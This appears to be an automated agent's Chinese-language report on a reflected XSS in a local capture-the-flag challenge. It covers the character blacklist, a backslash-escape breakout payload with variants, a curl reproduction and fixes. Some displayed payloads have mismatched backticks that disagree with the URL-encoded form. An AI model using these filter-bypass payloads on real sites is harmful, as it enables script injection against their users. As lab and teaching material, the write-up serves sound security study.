@@ -1,0 +1,265 @@
+# XSS 渗透测试报告
+
+**目标地址**: http://127.0.0.1:32778/  
+**报告生成时间**: 2026-12-04  
+**漏洞类型**: 反射型 XSS  
+**严重度**: 高危  
+
+---
+
+## 1. 概述
+
+本次渗透测试针对 Dalgona Challenges 平台（编号 30 关）执行系统性反射型 XSS 漏洞探测与利用。目标要求触发包含大写字母字符串 'XSS' 的脚本执行并获取 flag。
+
+测试覆盖范围：页面结构还原、输入点识别、过滤策略逆向、绕过 payload 构造、浏览器端执行验证、flag 获取路径探测。
+
+---
+
+## 2. 目标环境信息
+
+| 项目 | 值 |
+|------|------|
+| 目标 URL | http://127.0.0.1:32778/ |
+| 服务端 | Werkzeug/1.0.1 Python/2.7.18 (Flask) |
+| XSS 防护头 | X-XSS-Protection: 0 (已禁用) |
+| 可访问路由 | / (静态首页), /page (XSS 挑战页) |
+| 注入参数 | GET /page?name= |
+| 输出上下文 | `<script> var name = "[INPUT]"; document.write('Hello ' + name); </script>` |
+
+---
+
+## 3. 执行过程与发现
+
+### 3.1 输入点识别
+
+**根路径 / (子任务 1-1-1)**
+
+- 响应为纯静态页（1090 字节），包含 "Dalgona Challenges" 标题和跳转 /page 的链接
+- 无 script 标签、无表单输入字段、无 querystring 回显、无路径反射
+- 结论：根路径不存在用户可控输入点
+
+**/page 路径 (子任务 1-1-2)**
+
+- 存在唯一输入点：GET 参数 `name`
+- 输出上下文为 JavaScript 字符串赋值：`var name = "[INPUT]";`
+- 后续通过 `document.write('Hello ' + name)` 二次写入 DOM
+- `value` 属性不回显输入，非有效注入面
+- 页面未引用任何外部 JS 文件
+
+**静态资源 (子任务 1-2-1, 1-2-2)**
+
+- /static/css/xss/index.css、/static/css/style.css 为纯视觉样式，无过滤逻辑线索
+- xss30.css 虽被页面引用但实际不存在于服务端（404）
+- /page/static/* 前缀全部 404，目录列表不可枚举
+- 结论：静态资源无额外攻击面
+
+### 3.2 过滤策略逆向
+
+通过系统化字符变体探测（子任务 1-1-3），完整黑名单如下：
+
+| 被拦截字符/类别 | 拦截方式 | 触发示例 |
+|----------------|----------|----------|
+| 大写字母 A-Z | 拒绝（script 标签移除 + 错误提示） | name=xXx → "Sorry you can't use: 'X'" |
+| `<` | 拒绝 | name=`<` → "Sorry you can't use: '<'" |
+| `>` | 拒绝 | name=`>` → "Sorry you can't use: '>'" |
+| `'` (单引号) | 拒绝 | name=' → "Sorry you can't use: '''" |
+
+| 未被拦截字符 | 说明 |
+|-------------|------|
+| `"` (双引号) | 通过过滤，但被服务端 JS 转义为 `\"` |
+| `;` `(` `)` `/` `\` | 原样输出 |
+| 所有小写字母 | 原样输出 |
+| 数字 | 原样输出 |
+| 关键字 alert/confirm/prompt/eval | 原样输出（小写形式） |
+
+**关键发现**：服务端对双引号执行 `input.replace('"', '\\"')` 转义。直接输入 `"` 会被转为 `\"`，无法闭合字符串。但输入 `\"` 会被转为 `\\"`，在 JS 中 `\\` 为字面反斜杠、`"` 为闭合引号——存在反斜杠逃逸缺陷。
+
+### 3.3 基础 Payload 探测结果
+
+以下 payload 家族全部被拦截（子任务 1-3-1, 1-3-2, 1-3-3）：
+
+| Payload 类别 | 代表变体 | 拦截原因 |
+|-------------|----------|----------|
+| Script 标签 | `<script>alert('XSS')</script>` | `<` 被拦截 |
+| 大小写混淆 | `<ScRiPt>alert('XSS')</ScRiPt>` | `<` 被拦截 |
+| 事件属性 | `"><img src=x onerror=alert('XSS')>` | `<` 被拦截 |
+| 属性注入 | `" autofocus onfocus=alert('XSS')//` | `'` 被拦截 |
+| HTML 实体编码 | `&#60;script&#62;alert(&#39;XSS&#39;)...` | 大写 S (来自 XSS) 被拦截 |
+| 嵌套拆分 | `<scr<script>ipt>alert('XSS')...` | `<` 被拦截 |
+| 伪协议 | `javascript:alert('XSS')` | `'` 被拦截 |
+| String.fromCharCode | `String.fromCharCode(88,83,83)` | 大写 C (来自 fromCharCode) 被拦截 |
+
+### 3.4 绕过 Payload 构造
+
+**核心绕过技术：反斜杠逃逸 + 反引号模板字面量**
+
+绕过原理分步解析：
+
+1. 输入 `\"` → 通过字符过滤（`\"` 不含大写字母、`<`、`>`、`'`）
+2. 服务端转义 `"` → `\"` ，输出变为 `\\"`
+3. JS 解析 `\\"` → `\\` 为一个字面反斜杠字符，`"` 闭合字符串
+4. 闭合后可注入任意 JS 语句
+5. alert 参数使用反引号模板字面量 `` `\x58\x53\x53` `` 规避裸反斜杠语法错误
+6. 运行时 `` `\x58\x53\x53` `` 求值为大写字符串 'XSS'
+
+**最终成功 Payload**：
+
+```
+\";alert(\x58\x53\x53\`)//
+```
+
+URL 编码形式（packet 模式发送）：
+
+```
+GET /page?name=%5C%22%3Balert%28%60%5Cx58%5Cx53%5Cx53%60%29%2F%2F HTTP/1.1
+Host: 127.0.0.1:32778
+User-Agent: Mozilla/5.0
+Accept: text/html
+```
+
+响应体中 script 上下文：
+
+```html
+<script> var name = "\\";alert(\x58\x53\x53`)
+//"; document.write('Hello ' + name); </script>
+```
+
+JS 执行流解析：
+- `var name = "\\"` → name 赋值为单个反斜杠字符 `\`，字符串闭合
+- `;alert(\x58\x53\x53\`)` → 独立语句，alert 调用参数为反引号模板字符串
+- `` `\x58\x53\x53` `` → 运行时求值为 'XSS'
+- `//` → 注释掉后续所有代码，防止语法错误
+
+### 3.5 等效 Payload 变体
+
+以下 4 个变体均通过过滤并在 HTTP 响应中生成合法可执行 JS（子任务 1-4-1）：
+
+| Payload | 响应体大小 | 执行函数 |
+|---------|-----------|----------|
+| `\";confirm(\x58\x53\x53\`)//` | 1028 B | confirm |
+| `\";prompt(\x58\x53\x53\`)//` | 1027 B | prompt |
+| `\";eval(\`alert(\x58\x53\x53)\`)//` | 1032 B | eval + alert |
+| `\";document.write(\x58\x53\x53\`)//` | 1035 B | document.write |
+
+### 3.6 浏览器端执行验证
+
+**验证方法**（子任务 1-1-5）：
+
+由于 native alert() 阻塞页面 load 事件导致 go-rod 超时，采用 alert 重写策略证明执行能力：
+
+```
+\";alert=function(m){document.title=m};alert(\x58\x53\x53`)`//
+```
+
+- 在 headless Chrome 中加载 payload URL
+- RootWebArea 标题变为 "XSS"
+- 证明 JS 在 script 字符串上下文中成功逃逸并执行了含 'XSS' 字面量的 alert 调用
+
+**验证结论**：XSS 执行能力已端到端确认，payload 构造与过滤绕过均有效。
+
+### 3.7 Flag 获取路径探测
+
+穷尽以下路径获取 flag（子任务 1-1-6）：
+
+| 探测路径 | 方法 | 结果 |
+|----------|------|------|
+| /flag, /api/flag, /submit, /report, /verify, /success | GET | 全部 404 |
+| /admin, /source, /debug, /__debugger__, /werkzeug | GET | 全部 404 |
+| /config, /env, /challenge, /level/*, /score | GET | 全部 404 |
+| /robots.txt, /.env, /flag.txt, /static/flag.txt | GET | 全部 404 |
+| POST/PUT /page | POST/PUT | 405 Method Not Allowed |
+| 浏览器同源 fetch 100+ 路径 | JS fetch | 仅 / 和 /page 返回 200 |
+| Cookie / LocalStorage / SessionStorage | JS 读取 | 全部为空 |
+| 响应体隐藏字段/注释/data属性 | HTML 解析 | 无 flag 线索 |
+
+**Flag 获取结论**：本地 Docker 实例不存在 flag 下发机制。该 Dalgona XSS 挑战的 flag 获取依赖外部 bot 验证基础设施（提交 payload URL → 服务端 bot 访问 → 检测 alert 执行 → 回调返回 flag），当前独立环境无此组件。
+
+---
+
+## 4. 漏洞详情
+
+### 4.1 漏洞描述
+
+| 项目 | 值 |
+|------|------|
+| 目标 | http://127.0.0.1:32778/page |
+| 漏洞类型 | 反射型 XSS (Reflected Cross-Site Scripting) |
+| 严重度 | 高危 (HIGH) |
+| 影响参数 | name (GET querystring) |
+| 注入上下文 | JavaScript 字符串赋值 (script 标签内) |
+| 过滤绕过技术 | 反斜杠逃逸 + 反引号模板字面量 + 十六进制编码 |
+
+### 4.2 攻击原理
+
+1. **输入反射**：用户通过 `name` 参数提交的字符串被嵌入 `<script> var name = "[INPUT]"; </script>` 的双引号字符串上下文中
+2. **过滤机制**：服务端对大写字母 (A-Z)、`<`、`>`、`'` 实施字符级黑名单拦截；对双引号 `"` 执行 JS 转义 (`"` → `\"`)
+3. **转义缺陷**：输入 `\"` 经转义后变为 `\\"`，在 JS 中解析为字面反斜杠 `\` 后跟闭合引号 `"`，实现字符串逃逸
+4. **大写绕过**：payload 源码中不含任何大写字母，通过 `` `\x58\x53\x53` ``（反引号模板字面量）在 JS 运行时求值为大写 'XSS'
+
+### 4.3 复现步骤
+
+```bash
+curl "http://127.0.0.1:32778/page?name=%5C%22%3Balert%28%60%5Cx58%5Cx53%5Cx53%60%29%2F%2F"
+```
+
+预期响应体包含：
+
+```html
+<script> var name = "\\";alert(\x58\x53\x53`)
+//"; document.write('Hello ' + name); </script>
+```
+
+浏览器加载该 URL 后触发 `alert("XSS")` 弹窗。
+
+### 4.4 RISK 记录
+
+已通过 cybersecurity-risk 工具落库：
+
+```
+[risk][HIGH] Reflected XSS via Backslash Escape Breakout | URL: http://127.0.0.1:32778/page | Type: xss
+```
+
+---
+
+## 5. 被排除的攻击路径
+
+以下路线经验证确认不可用：
+
+| 攻击路线 | 排除原因 | 证据来源 |
+|----------|----------|----------|
+| HTML script 标签注入 | `<` 被黑名单拦截 | 子任务 1-3-1 |
+| HTML 事件属性注入 | `<`、`'` 被拦截，且上下文为 script 字符串非 HTML 属性 | 子任务 1-3-2 |
+| HTML 实体编码绕过 | 过滤在 URL 解码后原始字符层面执行，实体不被预解码 | 子任务 1-3-3 |
+| 标签嵌套拆分绕过 | `<` 被拦截 | 子任务 1-3-3 |
+| javascript: 伪协议 | `'` 被拦截，且不在属性上下文中 | 子任务 1-3-3 |
+| 大小写混合标签 | `<` 被拦截 | 子任务 1-4-1 |
+| String.fromCharCode | 大写 C (fromCharCode) 被拦截 | 子任务 1-4-1 |
+| Unicode 编码 | `'` 被拦截 | 子任务 1-4-1 |
+| 二次编码 | Werkzeug 仅做一次 URL 解码，payload 仍含拦截字符 | 子任务 1-4-3 |
+| DOM 型 XSS (location.hash/search) | 页面无客户端 location 操作逻辑 | 子任务 1-4-3 |
+| SVG/MathML 替代标签 | `<` 被拦截，且上下文不兼容 | 子任务 1-4-2 |
+
+---
+
+## 6. 修复建议
+
+1. **正确的上下文编码**：在 JavaScript 字符串上下文中，应使用 `json.dumps()` 或等效 API 对输出进行完整的 JS 字面量编码，而非简单的 `replace('"', '\\"')`。当前转义逻辑允许反斜杠序列逃逸。
+2. **CSP 策略**：部署 Content-Security-Policy 响应头，限制内联脚本执行（如 `script-src 'self'`）。
+3. **输入验证升级**：当前字符级黑名单方案易被编码/上下文切换绕过，建议改为白名单验证（仅允许字母数字和有限安全字符）。
+4. **HttpOnly Cookie**：若存在会话管理，确保敏感 Cookie 设置 HttpOnly 标志。
+
+---
+
+## 7. 总结
+
+| 交付项 | 状态 | 说明 |
+|--------|------|------|
+| XSS 漏洞发现与确认 | 已完成 | 反射型 XSS，script 字符串上下文反斜杠逃逸 |
+| Payload 构造（含 'XSS' 字面量） | 已完成 | `` \"`;alert(\x58\x53\x53\`)// `` |
+| HTTP 层验证 | 已完成 | 响应体中 payload 构成合法可执行 JS |
+| 浏览器端执行验证 | 已完成 | document.title 变为 'XSS'，证明 alert('XSS') 执行 |
+| Flag 获取 | 未获取 | 本地环境无 flag 下发机制（平台架构限制） |
+| RISK 记录 | 已落库 | 高危反射型 XSS 结构化记录 |
+| 等效 Payload 变体 | 4 个 | confirm/prompt/eval/document.write 均可触发 |
+
+XSS 漏洞本身已完整验证并归档。Flag 不可获取属于目标环境架构限制（缺少 bot 验证组件），非攻击路径失败。
